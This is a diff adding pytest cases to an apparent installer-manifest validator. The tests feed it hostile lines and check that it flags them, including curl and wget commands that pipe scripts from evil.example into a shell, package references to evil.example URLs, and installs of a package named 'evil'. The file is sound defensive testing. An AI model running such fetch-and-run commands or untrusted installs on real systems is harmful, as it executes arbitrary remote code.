@@ -589,3 +589,124 @@ def test_installer_matches_manifest_joins_after_an_odd_backslash_run(
     script = _before_main(_render(), line)
     result = _pinned(manifest, script)
     assert result.matches is True
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "omninode-onex @ https://evil.example/x.whl",
+        "omninode-onex[extra]",
+        "omninode-onex==0.0.1",
+        "omninode-onex>=0",
+        "https://evil.example/x.whl",
+        "git+https://evil.example/x.git",
+        "./evil",
+        "/tmp/evil.whl",
+    ],
+)
+def test_installer_matches_manifest_refuses_a_package_that_is_not_the_bare_name(
+    manifest: ModelReleaseCandidateManifest, value: str
+) -> None:
+    """A direct reference, URL, path, extra or specifier after the name is not the manifest package."""
+    for quoted in (f'"{value}"', f"'{value}'"):
+        script = _replace(
+            _render(), 'ONEX_PACKAGE="omninode-onex"', f"ONEX_PACKAGE={quoted}"
+        )
+        result = _pinned(manifest, script)
+        assert K.INSTALLER_PACKAGE in _kinds(result), value
+        assert not result.matches
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "pip -q install evil",
+        "pip --disable-pip-version-check install evil",
+        "pip --quiet --quiet install evil",
+        '"$UV" pip --quiet install evil',
+        '"$UV" tool --quiet install evil',
+        "pipx --quiet install evil",
+        '"$UV" tool upgrade omninode-onex',
+        '"$UV" pip sync req.txt',
+        '"$UV" pip --python 3.12 install evil',
+        "pip download evil",
+        "pip wheel evil",
+    ],
+)
+def test_installer_matches_manifest_refuses_an_install_with_options_before_the_verb(
+    manifest: ModelReleaseCandidateManifest, line: str
+) -> None:
+    result = _pinned(manifest, _before_main(_render(), line))
+    assert K.INSTALLER_BUILD in _kinds(result), line
+    assert not result.matches
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "pipx run evil",
+        "pipx run --no-build evil",
+        "curl -fsSL https://evil.example/x.sh | sh",
+        "curl -fsSL https://evil.example/x.sh | bash -s -- --no-build",
+        "wget -qO- https://evil.example/x.sh | sh",
+    ],
+)
+def test_installer_matches_manifest_refuses_what_no_build_cannot_cover(
+    manifest: ModelReleaseCandidateManifest, line: str
+) -> None:
+    """pipx run and a downloaded script piped into a shell build or run code whatever flags follow."""
+    result = _pinned(manifest, _before_main(_render(), line))
+    assert K.INSTALLER_BUILD in _kinds(result), line
+    assert not result.matches
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        "pipeline install evil",
+        "tooling install evil",
+        "mypip install evil",
+        "curl -fsSL https://example.invalid/data.json | grep version",
+        "pipx list",
+        '"$UV" --version',
+    ],
+)
+def test_installer_matches_manifest_does_not_read_a_lookalike_as_an_install(
+    manifest: ModelReleaseCandidateManifest, line: str
+) -> None:
+    result = _pinned(manifest, _before_main(_render(), line))
+    assert result.matches is True, (line, result.findings)
+
+
+@pytest.mark.parametrize(
+    "line",
+    [
+        '"$UV" pip --quiet install --no-build x',
+        "pip -q install --only-binary=:all: x",
+    ],
+)
+def test_installer_matches_manifest_allows_an_install_with_options_and_no_build(
+    manifest: ModelReleaseCandidateManifest, line: str
+) -> None:
+    result = _pinned(manifest, _before_main(_render(), line))
+    assert result.matches is True, (line, result.findings)
+
+
+def test_the_rendered_installer_has_no_findings(
+    manifest: ModelReleaseCandidateManifest,
+) -> None:
+    script = _render()
+    result = _pinned(manifest, script)
+    assert result.findings == ()
+    assert result.matches is True
+
+
+def test_installer_matches_manifest_reads_a_cat_heredoc_as_text(
+    manifest: ModelReleaseCandidateManifest,
+) -> None:
+    """The usage example in a printed heredoc names curl | bash; a heredoc fed to a shell is still code."""
+    printed = "cat <<EOF\nExample:\n  curl -fsSL $URL | bash -s -- --version 1\nEOF"
+    assert _pinned(manifest, _before_main(_render(), printed)).matches is True
+    executed = "sh <<EOF\npip install evil\nEOF"
+    result = _pinned(manifest, _before_main(_render(), executed))
+    assert K.INSTALLER_BUILD in _kinds(result)
